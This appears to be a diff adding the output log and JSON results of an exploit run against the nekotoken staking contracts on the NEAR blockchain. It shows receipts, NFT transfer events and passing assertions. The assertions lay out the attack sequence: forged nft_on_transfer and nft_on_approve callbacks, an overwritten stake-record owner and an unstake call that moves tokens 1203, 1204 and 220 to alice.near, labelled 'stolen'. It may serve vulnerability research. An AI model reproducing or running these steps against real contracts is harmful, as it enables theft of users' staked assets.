@@ -1,0 +1,137 @@
+Receipts: MVo1wiBaMXTNcyTaTGZP3MZkJzZAw37ZCrSegaC35rC, GyTSAj5E6br3Ry483CywgeLUegsWKSs79b1Ba3oevQGL
+	Log [stake.nekotoken.near]: EVENT_JSON:{"standard":"nep171","version":"nft-1.0.0","event":"nft_transfer","data":[{"old_owner_id":"stake.nekotoken.near","new_owner_id":"alice.near","token_ids":["1203"]}]}
+Receipts: 9vPLZHu2tLg84eBDxCwWTdEniLSyqPzXe3XGEkJocd2i, 9Y2c7myWpm6ahZGZvvYinn1vFPe3xD6om6oBHNB2iDi
+	Log [stake.nekotoken.near]: EVENT_JSON:{"standard":"nep171","version":"nft-1.0.0","event":"nft_transfer","data":[{"old_owner_id":"stake.nekotoken.near","new_owner_id":"alice.near","token_ids":["1204"]}]}
+Receipts: FJ7iZLDdvzbLNttdy3yDCDezWrR5yEs81D7kmgS3j1Wk, FtoQxyh2T7Q4g5gWh6vXnFLaRShuP9hSNzLx4quyAzWa, ENLZGQahz3gsdFjkzVaqEVbbmSu945w7t8a18xDahjWw
+	Log [ft.nekotoken.near]: 
+Receipts: 53bWbVY3Bkq1gUza3aXT8F88ACUtVJSriYbes8yKgsbH, 4GoJwW6tYd2BqTLXnU12da19HpZj2k5eudGJ7JRGX8Nd
+Receipts: 7wqaZJPGMaq6Wr5zCp7T4AaePCSE4v4dAxi834fyyQXp, HUQgX1mJMm22TB7fcjAcz6rQARYwV4EJ38F9A2n7j4FN, 5kL9bb1F3gzSo5Br6zx8SmKRRfwz5tWMwaX574ikwE9b, GqHJ3ox7bHEgoMsnrXpqvcyRSnChmrHy9ShF6adZ5qsB
+	Log [ft.nekotoken.near]: The account is already registered, refunding the deposit
+Receipts: 5xzageNVneHF4JqegTJFCHNejKPVkyNr9nJUTQq2vTRw, DG4A1sdpS6gcYYUnuHjgZndDushMsmVkTgQ4LiQQEcCx
+	Log [ft.nekotoken.near]: EVENT_JSON:{"standard":"nep171","version":"nft-1.0.0","event":"nft_transfer","data":[{"old_owner_id":"ft.nekotoken.near","new_owner_id":"alice.near","token_ids":["220"]}]}
+{
+  "block": 231029815,
+  "block_hash": "A3gWxodrVa4uuQNbVG7AZWH86nGRevKL78fe9va13VK7",
+  "steps": [
+    {
+      "exploit": "stake.nekotoken.near",
+      "token_id": "1203",
+      "initial_owner": "stake.nekotoken.near",
+      "final_owner": "alice.near",
+      "forged_stake_owner": "alice.near"
+    },
+    {
+      "exploit": "stake.nekotoken.near",
+      "token_id": "1204",
+      "initial_owner": "stake.nekotoken.near",
+      "final_owner": "alice.near",
+      "forged_stake_owner": "alice.near"
+    },
+    {
+      "exploit": "ft.nekotoken.near",
+      "token_id": "220",
+      "initial_owner": "ft.nekotoken.near",
+      "final_owner": "alice.near",
+      "forged_stake_owner": "alice.near"
+    }
+  ],
+  "assertions": [
+    {
+      "name": "GFF token 1203 initially owned by stake.nekotoken.near",
+      "ok": true
+    },
+    {
+      "name": "GFF token 1204 initially owned by stake.nekotoken.near",
+      "ok": true
+    },
+    {
+      "name": "GFF token 220 initially owned by ft.nekotoken.near",
+      "ok": true
+    },
+    {
+      "name": "oldstake.set_nft_id(alice) 1203",
+      "ok": true
+    },
+    {
+      "name": "oldstake.nft_on_transfer forgery 1203",
+      "ok": true
+    },
+    {
+      "name": "stake record owner overwritten 1203",
+      "ok": true
+    },
+    {
+      "name": "oldstake.set_nft_id(restore) 1203",
+      "ok": true
+    },
+    {
+      "name": "oldstake.nft_unstake 1203",
+      "ok": true
+    },
+    {
+      "name": "GFF token 1203 stolen to alice.near",
+      "ok": true
+    },
+    {
+      "name": "oldstake.set_nft_id(alice) 1204",
+      "ok": true
+    },
+    {
+      "name": "oldstake.nft_on_transfer forgery 1204",
+      "ok": true
+    },
+    {
+      "name": "stake record owner overwritten 1204",
+      "ok": true
+    },
+    {
+      "name": "oldstake.set_nft_id(restore) 1204",
+      "ok": true
+    },
+    {
+      "name": "oldstake.nft_unstake 1204",
+      "ok": true
+    },
+    {
+      "name": "GFF token 1204 stolen to alice.near",
+      "ok": true
+    },
+    {
+      "name": "oldft storage_deposit alice",
+      "ok": true
+    },
+    {
+      "name": "oldft.nft_on_approve forgery 220",
+      "ok": true
+    },
+    {
+      "name": "oldft stake record owner overwritten 220",
+      "ok": true
+    },
+    {
+      "name": "oldft.nft_unstake 220",
+      "ok": true
+    },
+    {
+      "name": "GFF token 220 stolen to alice.near",
+      "ok": true
+    }
+  ],
+  "initial": {
+    "gff_owner_1203": "stake.nekotoken.near",
+    "gff_owner_220": "ft.nekotoken.near",
+    "gff_supply_for_stake": "844",
+    "gff_supply_for_oldft": "195",
+    "stake_staked_total": 844,
+    "oldft_staked_total": 198,
+    "old_stake_neko": 7010367.034546621,
+    "oldft_neko": 8979120,
+    "cookie_neko": 8471.44572071042
+  },
+  "final": {
+    "gff_owner_1203": "alice.near",
+    "gff_owner_1204": "alice.near",
+    "gff_owner_220": "alice.near"
+  },
+  "ok": true
+}
